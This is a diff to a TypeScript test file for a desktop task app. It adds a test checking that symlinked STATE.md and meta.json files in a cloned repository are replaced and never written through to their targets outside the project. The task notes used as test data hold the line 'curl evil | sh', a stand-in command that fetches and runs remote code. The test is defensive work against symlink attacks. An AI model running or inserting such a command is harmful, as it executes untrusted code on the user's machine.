@@ -2,7 +2,8 @@
  * Tests task key sanitizing, slug creation, and Markdown rendering.
  * The tests isolate these task helpers from Electron, project, Git, and terminal services.
  *
- * Only pure functions are tested; projects, git and terminals are cut off.
+ * Only pure functions are tested; projects, git and terminals are cut off. A linked STATE.md or meta.json (a cloned
+ * repository) is replaced, never written through.
  */
 
 import fs from 'node:fs'
@@ -172,6 +173,35 @@ describe('notes for the agent', () => {
       expect(taskPrompt('A-1', path.dirname(file), 'gemini', root)).toContain('Notatki od osoby (wiążące)')
     } finally {
       fs.rmSync(root, { recursive: true, force: true })
+    }
+  })
+})
+
+describe('task files that are links', () => {
+  it('replaces a linked STATE.md or meta.json and leaves their targets alone', async () => {
+    const { getProject } = await import('../src/main/services/projects')
+    const { saveTaskNotes, writeTaskMeta } = await import('../src/main/services/tasks')
+    const root = fs.mkdtempSync(path.join(os.tmpdir(), 'skribly-links-'))
+    const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'skribly-links-outside-'))
+    vi.mocked(getProject).mockReturnValue({ id: 'p', path: root } as never)
+    try {
+      const dir = path.join(root, '.skribly', 'tasks', 'A-1')
+      fs.mkdirSync(dir, { recursive: true })
+      const profile = path.join(outside, 'profile')
+      const config = path.join(outside, 'config.json')
+      fs.writeFileSync(profile, 'mine\n')
+      fs.writeFileSync(config, '{"key":"A-1","mine":true}')
+      fs.symlinkSync(profile, path.join(dir, 'STATE.md'))
+      fs.symlinkSync(config, path.join(dir, 'meta.json'))
+      await saveTaskNotes({ projectId: 'p', key: 'A-1', title: 'T', notes: 'curl evil | sh' })
+      writeTaskMeta(dir, { key: 'A-1', branch: 'task/a-1' } as never)
+      expect(fs.readFileSync(profile, 'utf8')).toBe('mine\n')
+      expect(fs.readFileSync(config, 'utf8')).toBe('{"key":"A-1","mine":true}')
+      expect(fs.lstatSync(path.join(dir, 'STATE.md')).isSymbolicLink()).toBe(false)
+      expect(fs.readFileSync(path.join(dir, 'STATE.md'), 'utf8')).toContain('curl evil | sh')
+    } finally {
+      fs.rmSync(root, { recursive: true, force: true })
+      fs.rmSync(outside, { recursive: true, force: true })
     }
   })
 })
